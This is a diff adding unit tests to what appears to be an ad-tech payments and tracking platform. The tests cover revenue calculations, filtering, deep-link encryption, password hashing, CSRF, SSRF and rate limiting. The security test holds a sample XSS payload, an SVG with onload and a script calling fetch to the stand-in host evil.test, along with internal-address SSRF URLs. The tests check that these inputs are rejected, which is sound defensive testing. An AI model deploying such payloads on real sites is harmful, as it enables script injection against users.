+  // 2. Single-pass O(C + B + P) revenue summary matches expected totals & per-campaign breakdowns
+  const revSummary = calculateRevenueSummaryMetrics(
+    [
+      {
+        id: 'BIL-1',
+        invoiceNumber: 'INV-1',
+        advertiserName: 'Alpha',
+        campaignId: 'CMP-DSA-1',
+        offerId: 'OFR-DSA-1',
+        campaignName: 'Fintech Alpha',
+        sourceAmount: 1000,
+        sourceCurrency: 'INR',
+        exchangeRateToInr: 1,
+        amountInr: 1000,
+        status: 'Received',
+        paymentMethod: 'NEFT',
+        gatewayReference: 'REF-1',
+        idempotencyKey: 'IDEMP-1',
+        billingPeriod: 'Mar 2026',
+        transactionDate: '2026-03-20T00:00:00.000Z',
+      },
+      {
+        id: 'BIL-2',
+        invoiceNumber: 'INV-2',
+        advertiserName: 'Beta',
+        campaignId: 'CMP-DSA-2',
+        offerId: 'OFR-DSA-2',
+        campaignName: 'Credit Beta',
+        sourceAmount: 10,
+        sourceCurrency: 'USD',
+        exchangeRateToInr: 85,
+        amountInr: 850,
+        status: 'Unpaid Invoice',
+        paymentMethod: 'Wire',
+        gatewayReference: 'REF-2',
+        idempotencyKey: 'IDEMP-2',
+        billingPeriod: 'Mar 2026',
+        transactionDate: '2026-03-21T00:00:00.000Z',
+      },
+    ],
+    [
+      {
+        id: 'PAY-1',
+        recipientName: 'User 1',
+        recipientIdentifier: 'u1@okaxis',
+        recipientType: 'User',
+        campaignId: 'CMP-DSA-1',
+        offerId: 'OFR-DSA-1',
+        campaignName: 'Fintech Alpha',
+        advertiserName: 'Alpha',
+        relatedConversionId: 'CV-2',
+        paymentMethod: 'UPI',
+        sourceAmount: 400,
+        sourceCurrency: 'INR',
+        exchangeRateToInr: 1,
+        amountInr: 400,
+        status: 'Paid',
+        executionMode: 'live_reconciled',
+        gatewayReference: 'UTR-1',
+        idempotencyKey: 'PAY-IDEMP-1',
+        createdDate: '2026-03-20T00:00:00.000Z',
+        paidDate: '2026-03-20T00:05:00.000Z',
+        auditTrail: [],
+      },
+    ],
+    baseCampaigns
+  );
+  assert.equal(revSummary.totalBillingsReceivedInr, 1000);
+  assert.equal(revSummary.unpaidInvoicesInr, 850);
+  assert.equal(revSummary.totalPaymentsMadeInr, 400);
+  assert.equal(revSummary.outstandingBalanceInr, 600);
+  assert.equal(revSummary.campaignBreakdown.length, 2);
+  assert.equal(revSummary.campaignBreakdown[0].campaignId, 'CMP-DSA-1');
+  assert.equal(revSummary.campaignBreakdown[0].outstandingBalanceInr, 600);
+  assert.equal(revSummary.campaignBreakdown[0].netMarginInr, 600);
+
+  // 3. Monthly submission/conversion series handles 10,000+ timestamps without Math.max stack overflow
+  const bulkSubs = Array.from({ length: 12000 }, (_, i) => ({
+    id: `SUB-${i}`,
+    timestamp: '2026-04-01T00:00:00.000Z',
+  }));
+  const monthlySeries = buildMonthlySubmissionConversionSeries(bulkSubs, convs);
+  assert.equal(monthlySeries.length, 12);
+  assert.equal(monthlySeries[3].submissions, 12000); // April
+
+  // 4. Hoisted facet + date-window filtering returns exact subset
+  const nowIso = new Date().toISOString();
+  const oldIso = '2020-01-01T00:00:00.000Z';
+  const filtered = filterRecordsByQueryAndFacets(
+    [
+      { id: '1', name: 'Upstox Alpha', status: 'active', createdAt: nowIso },
+      { id: '2', name: 'Upstox Old', status: 'active', createdAt: oldIso },
+      { id: '3', name: 'Upstox Paused', status: 'paused', createdAt: nowIso },
+    ],
+    {
+      searchQuery: 'upstox',
+      searchKeys: ['name'],
+      facets: { status: 'active' },
+      dateKey: 'createdAt',
+      datePreset: '7d',
+    }
+  );
+  assert.deepEqual(
+    filtered.map((r) => r.id),
+    ['1']
+  );
+});
+
+test('security hardening: cxdl2 stealth deep-link encryption uses unique CSPRNG nonces and rejects tampering', async () => {
+  const { encodeStealthDeepLinkPayload, decodeStealthDeepLinkPayload } =
+    await import('./crosx-logic.ts');
+
+  const destUrl = 'https://advertiser.in/offer?click_id=user%40okicici&sub1=r9988abc';
+  const tokenA = encodeStealthDeepLinkPayload(destUrl, 'r9988abc');
+  const tokenB = encodeStealthDeepLinkPayload(destUrl, 'r9988abc');
+  assert.equal(tokenA.startsWith('cxdl2_'), true);
+  assert.equal(tokenB.startsWith('cxdl2_'), true);
+  assert.notEqual(tokenA, tokenB);
+
+  const decoded = decodeStealthDeepLinkPayload(tokenA, 'r9988abc');
+  assert.equal(decoded, destUrl);
+
+  assert.equal(decodeStealthDeepLinkPayload(tokenA, 'other123'), null);
+  const parts = tokenA.split('_');
+  const tamperedCipher =
+    parts[2].slice(0, -1) + (parts[2].endsWith('a') ? 'b' : 'a');
+  assert.equal(
+    decodeStealthDeepLinkPayload(
+      `${parts[0]}_${parts[1]}_${tamperedCipher}_${parts[3]}`,
+      'r9988abc'
+    ),
+    null
+  );
+});
+
+test('security hardening: scrypt bounds, SVG data-URI script blocking, SSRF CIDR blocking, and CSRF checks', async () => {
+  const {
+    hashAdminPasswordScrypt,
+    verifyAdminPasswordScrypt,
+    inspectPayloadForMaliciousPatterns,
+    enforceUpstashDistributedRateLimit,
+  } = await import('./security-shield.ts');
+  const { validateProfileAvatarUpload } = await import('./auth-rbac.ts');
+  const { isSameOriginMutationRequest } = await import('./edge-security.ts');
+  const { validateSafeOutboundCallbackUrl } = await import(
+    './backend-tracking-engine.ts'
+  );
+
+  const validHash = hashAdminPasswordScrypt('StrongPass#2026!');
+  assert.equal(verifyAdminPasswordScrypt('StrongPass#2026!', validHash), true);
+  assert.equal(verifyAdminPasswordScrypt('WrongPass#2026!', validHash), false);
+  const digestPart = validHash.split('$').pop() || '';
+  assert.equal(
+    verifyAdminPasswordScrypt('StrongPass#2026!', `scrypt$99999999$8$1$short$${digestPart}`),
+    false
+  );
+  assert.equal(
+    verifyAdminPasswordScrypt('StrongPass#2026!', `scrypt$16384$8$1$tiny$${digestPart}`),
+    false
+  );
+
+  const maliciousSvg =
+    'data:image/svg+xml;base64,' +
+    Buffer.from('<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"><script>fetch("https://evil.test")</script></svg>').toString('base64');
+  assert.equal(
+    inspectPayloadForMaliciousPatterns({ avatarUrl: maliciousSvg }, 'body').safe,
+    false
+  );
+  assert.equal(
+    validateProfileAvatarUpload({ dataUrl: maliciousSvg }).valid,
+    false
+  );
+
+  const validPng =
+    'data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNk+M9QDwADhgGAWjR9awAAAABJRU5ErkJggg==';
+  assert.equal(
+    inspectPayloadForMaliciousPatterns({ avatarUrl: validPng }, 'body').safe,
+    true
+  );
+  assert.equal(validateProfileAvatarUpload({ dataUrl: validPng }).valid, true);
+
+  assert.equal(
+    isSameOriginMutationRequest({
+      origin: 'https://evil-attacker.example',
+      host: 'crosmo.crosx.in',
+      requestedWith: 'XMLHttpRequest',
+    }),
+    false
+  );
+  assert.equal(
+    isSameOriginMutationRequest({
+      origin: 'https://crosmo.crosx.in',
+      host: 'crosmo.crosx.in',
+    }),
+    true
+  );
+
+  assert.equal(
+    validateSafeOutboundCallbackUrl('http://198.18.0.1/callback').valid,
+    false
+  );
+  assert.equal(
+    validateSafeOutboundCallbackUrl('http://[::ffff:100.64.0.5]/internal').valid,
+    false
+  );
+  assert.equal(
+    validateSafeOutboundCallbackUrl('https://callbacks.partner-network.example/pb').valid,
+    true
+  );
+
+  let lastAllowed = true;
+  for (let i = 0; i < 40; i += 1) {
+    const res = await enforceUpstashDistributedRateLimit('198.51.100.77', 'login_bruteforce');
+    lastAllowed = res.allowed;
+    if (!lastAllowed) break;
+  }
+  assert.equal(lastAllowed, false);
+});
+
+
+
+
 
 
